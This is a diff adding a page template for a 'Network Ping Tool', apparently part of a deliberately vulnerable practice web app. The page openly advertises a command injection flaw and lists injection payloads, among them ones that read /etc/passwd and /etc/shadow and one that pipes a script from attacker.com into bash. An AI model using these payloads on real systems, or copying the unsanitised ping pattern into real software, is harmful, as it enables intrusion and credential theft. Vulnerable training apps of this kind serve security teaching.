@@ -1,0 +1,43 @@
+{% extends 'base.html' %}
+{% block title %}Ping Tool — JobOnStreet{% endblock %}
+{% block content %}
+<style>
+.tool-wrap{padding:40px 20px;max-width:700px;margin:0 auto}
+.output{background:#1a1a2e;color:#00ff41;font-family:monospace;padding:20px;border-radius:8px;white-space:pre-wrap;font-size:13px;margin-top:16px;min-height:120px;max-height:400px;overflow-y:auto}
+</style>
+<div class="tool-wrap">
+  <h1 style="font-size:28px;font-weight:800;margin-bottom:4px">🔧 Network Ping Tool</h1>
+  <p style="color:#888;margin-bottom:24px">Test connectivity to any host</p>
+
+  <div class="card">
+    <div style="background:#f8d7da;border:1px solid #f5c6cb;border-radius:6px;padding:10px 14px;font-size:12px;color:#721c24;margin-bottom:20px">
+      🔓 <strong>Command Injection Vulnerability:</strong><br>
+      Try: <code>8.8.8.8; cat /etc/passwd</code><br>
+      Try: <code>8.8.8.8 && whoami</code><br>
+      Try: <code>8.8.8.8 | ls -la /</code><br>
+      Try: <code>; curl http://attacker.com/shell.sh | bash</code>
+    </div>
+    <form method="POST">
+      <div class="form-group">
+        <label>Enter Hostname or IP Address</label>
+        <input type="text" name="host" placeholder="e.g. google.com or 8.8.8.8" value="{{ request.form.get('host','') }}">
+      </div>
+      <button type="submit" class="btn btn-red">Run Ping</button>
+    </form>
+    {% if result %}
+    <div class="output">{{ result }}</div>
+    {% endif %}
+  </div>
+
+  <div class="card" style="margin-top:20px;background:#1a1a2e;color:#fff">
+    <h4 style="color:#e94560;margin-bottom:12px">🔓 Other Injection Payloads to Try</h4>
+    <div style="font-family:monospace;font-size:12px;display:flex;flex-direction:column;gap:8px;color:#aaa">
+      <div><span style="color:#e94560">$</span> 8.8.8.8; id</div>
+      <div><span style="color:#e94560">$</span> 8.8.8.8; uname -a</div>
+      <div><span style="color:#e94560">$</span> 8.8.8.8; cat /etc/shadow</div>
+      <div><span style="color:#e94560">$</span> 8.8.8.8 `whoami`</div>
+      <div><span style="color:#e94560">$</span> $(cat /etc/passwd)</div>
+    </div>
+  </div>
+</div>
+{% endblock %}
